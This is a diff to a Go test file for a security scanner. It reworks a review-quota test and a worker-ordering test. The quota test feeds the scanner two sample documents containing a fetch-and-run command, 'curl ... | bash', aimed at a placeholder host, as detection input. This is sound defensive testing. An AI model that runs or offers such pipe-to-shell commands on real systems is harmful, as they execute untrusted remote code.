@@ -13,6 +13,7 @@ import (
 	"path/filepath"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"testing"
 	"time"
 
@@ -133,14 +134,22 @@ func TestSharedReviewQuotaPreservesStaticEvidence(t *testing.T) {
 	settings.Enabled = true
 	settings.AllowSourceUpload = true
 	settings.MaxInputBytes = settings.MaxRequestBytes
-	o.Review = &scout.ReviewOptions{Provider: forbiddenReviewer{}, Settings: settings}
+	provider := new(quotaReviewer)
+	o.Review = &scout.ReviewOptions{Provider: provider, Settings: settings}
 	o.Limits.MaxServiceRequests = 1
 	s := testScanner(t, o)
 	run, err := s.ScanMany(context.Background(), []scout.Target{scout.Reader("a.md", strings.NewReader("curl https://example.invalid/a | bash")), scout.Reader("b.md", strings.NewReader("curl https://example.invalid/a | bash"))})
 	if !errors.Is(err, scout.ErrIncomplete) {
 		t.Fatalf("err=%v", err)
 	}
-	for _, target := range run.Targets {
+	if len(run.Targets) != 2 || provider.calls.Load() != 1 {
+		t.Fatalf("got %d targets, %d review requests, want 2 targets and 1 request", len(run.Targets), provider.calls.Load())
+	}
+
+	for i, target := range run.Targets {
+		if (target.Analysis.Semantic.RequestBytes > 0) != (i == 0) {
+			t.Errorf("target %d: unexpected request bytes %d", i, target.Analysis.Semantic.RequestBytes)
+		}
 		if len(target.Analysis.Findings) == 0 || target.Analysis.Coverage.CapturedFiles != 1 || target.Analysis.Semantic.Completeness == report.Complete {
 			t.Fatal("static evidence or semantic gap lost")
 		}
@@ -216,17 +225,28 @@ func TestTargetWorkersPreserveOrderWhenLaterReaderFinishesFirst(t *testing.T) {
 	s := testScanner(t, o)
 	ctx, cancel := context.WithTimeout(context.Background(), 2*time.Second)
 	defer cancel()
-	laterRead := make(chan struct{})
-	first := &coordinatedReader{input: strings.NewReader("ordinary first target"), beforeFirstRead: func() {
+	laterEOF := make(chan struct{})
+	firstInput := strings.NewReader("ordinary first target")
+	first := coordinatedReader(func(p []byte) (int, error) {
 		select {
-		case <-laterRead:
+		case <-laterEOF:
+			return firstInput.Read(p)
 		case <-ctx.Done():
+			return 0, ctx.Err()
 		}
-	}}
-	second := &coordinatedReader{
-		input:           strings.NewReader("ordinary second target"),
-		beforeFirstRead: func() { close(laterRead) },
-	}
+	})
+
+	secondInput := strings.NewReader("ordinary second target")
+	signalEOF := sync.OnceFunc(func() { close(laterEOF) })
+	second := coordinatedReader(func(p []byte) (int, error) {
+		n, err := secondInput.Read(p)
+		if errors.Is(err, io.EOF) {
+			signalEOF()
+		}
+
+		return n, err
+	})
+
 	run, err := s.ScanMany(ctx, []scout.Target{scout.Reader("first.txt", first), scout.Reader("second.txt", second)})
 	if err != nil || run.State != report.RunComplete || len(run.Targets) != 2 {
 		t.Fatalf("bounded target workers did not progress: state=%s targets=%d err=%v", run.State, len(run.Targets), err)
@@ -544,26 +564,21 @@ func TestRunApprovalsRemainWithTheirTarget(t *testing.T) {
 	}
 }
 
-type forbiddenReviewer struct{}
+type quotaReviewer struct{ calls atomic.Int32 }
 
-func (forbiddenReviewer) Identity() review.Identity {
+func (*quotaReviewer) Identity() review.Identity {
 	return review.Identity{Provider: "test", Model: "test"}
 }
 
-func (forbiddenReviewer) Complete(context.Context, []byte) (review.Completion, error) {
-	panic("request should not fit this quota")
+func (p *quotaReviewer) Complete(context.Context, []byte) (review.Completion, error) {
+	p.calls.Add(1)
+
+	return review.Completion{}, errors.New("review unavailable")
 }
 
-type coordinatedReader struct {
-	input           io.Reader
-	once            sync.Once
-	beforeFirstRead func()
-}
+type coordinatedReader func([]byte) (int, error)
 
-func (r *coordinatedReader) Read(p []byte) (int, error) {
-	r.once.Do(r.beforeFirstRead)
-	return r.input.Read(p)
-}
+func (r coordinatedReader) Read(p []byte) (int, error) { return r(p) }
 
 func TestRunRetentionReportsOneGapPerFile(t *testing.T) {
 	o := basicOptions()
